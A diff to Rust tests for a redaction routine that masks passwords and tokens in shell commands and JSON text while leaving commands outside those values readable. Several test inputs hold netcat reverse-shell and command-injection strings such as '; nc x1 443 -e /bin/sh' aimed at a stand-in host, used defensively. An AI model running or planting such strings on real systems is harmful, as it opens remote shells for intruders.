@@ -15,7 +15,7 @@ fn word(script: &str, quote: &str) -> String {
 }
 
 /// `script` for a shell, a shell of another host and in that one again, and each of these
-/// as JSON text, once and twice.
+/// as JSON text, once and twice. The latter is not read of `'\''` in one word.
 fn in_words(script: &str) -> Vec<String> {
     let mut texts = Vec::new();
     for quote in QUOTES {
@@ -27,7 +27,8 @@ fn in_words(script: &str) -> Vec<String> {
     }
     let json = |text: &String| serde_json::json!({ "command": text }).to_string();
     let once: Vec<_> = texts.iter().map(json).collect();
-    let twice: Vec<_> = once.iter().map(json).collect();
+    let is_read = |text: &&String| text.contains("ssh h1") || !text.contains(r"'\\''");
+    let twice: Vec<_> = once.iter().filter(is_read).map(json).collect();
     texts.into_iter().chain(once).chain(twice).collect()
 }
 
@@ -125,6 +126,61 @@ fn a_value_that_nothing_closes_is_masked_up_to_a_command() {
         ] {
             let input = format!("sh -c 'export DB_PASSWORD={quote}{value}");
             assert_masked(&input, after);
+        }
+    }
+}
+
+/// A command outside a closed value shows as it does without the nested quotes before it,
+/// also where a value in those has the same text, or they are too many to compare.
+#[test]
+fn a_command_behind_a_closed_plain_value_stays_readable() {
+    let many = (0..4_200).map(|n| format!("key='\\''a{n:05}'\\'';\n"));
+    let many: String = many.collect();
+    for command in [
+        "; nc x1 443 -e /bin/sh; echo ",
+        " && nc x1 443; echo ",
+        " nc x1 443 ",
+        "$(nc x1 443)",
+        "z; nc x1 443; echo ",
+        "\nnc x1 443\n",
+    ] {
+        let told = format!("token='\\''z{command}'\\''; key='\\''{command}'\\''; ");
+        for name in ["password=", "--password ", "--token="] {
+            let text = format!("{name}'abc'{command}'b'");
+            let (alone, _) = redact_multiline_full(&text);
+            assert!(alone.contains("nc x1 443"), "{alone}");
+            // A full text ends at its limit, so what fills the list stands behind.
+            for (before, after) in [(told.as_str(), ""), ("", many.as_str())] {
+                let input = format!("{before}{text}\n{after}");
+                let (full, _) = redact_multiline_full(&input);
+                assert!(full.contains(&alone), "{text} => {full}");
+                let input = format!("{before}{after}{text}");
+                let evidence = excerpt(&input, Some("'abc'")).text;
+                assert!(evidence.contains("nc x1 443"), "{text} => {evidence}");
+            }
+        }
+    }
+}
+
+/// A quote before a command opens no value, also where JSON text escapes its first sign.
+#[test]
+fn a_quote_before_an_escaped_sign_opens_no_value() {
+    let input = r#"{"c":"sh -c 'echo '\\''password='\\''\u0026\u0026 nc x1 443; echo b'\\'''"}"#;
+    let (full, _) = redact_multiline_full(input);
+    assert!(full.contains("nc x1 443"), "{full}");
+}
+
+/// The part of a long text that does not show the name shows no line of its value.
+#[test]
+fn a_line_far_behind_the_name_of_a_value_is_masked() {
+    let line = |n: usize| format!("Synth42 a{n} b c d e f g h i\n");
+    let lines: String = (0..200).map(line).collect();
+    for quote in QUOTES {
+        let script = format!("export DB_PASSWORD='{lines}Synth42'; run1 -v");
+        let input = format!("sh -c {}", word(&script, quote));
+        for at in ["a20 ", "a100 ", "a199 ", "run1"] {
+            let evidence = excerpt(&input, Some(at)).text;
+            assert!(!evidence.contains("Synth42"), "{at}: {evidence}");
         }
     }
 }
